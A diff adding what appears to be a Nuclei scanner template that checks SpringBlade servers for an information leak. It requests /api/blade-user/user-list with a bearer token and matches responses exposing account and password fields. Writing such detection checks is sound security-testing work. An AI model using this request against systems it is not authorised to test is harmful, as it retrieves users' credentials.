@@ -1,0 +1,35 @@
+id: springblade-info-leak
+info:
+  name: SpringBlade - Information Leakage
+  severity: high
+  tags:
+  - springblade
+  - blade
+  - info-leak
+  - vuln
+requests:
+- raw:
+  - 'GET /api/blade-user/user-list HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Blade-Auth: bearer {{bearer}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"success":true'
+    - '"account":'
+    - '"password":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
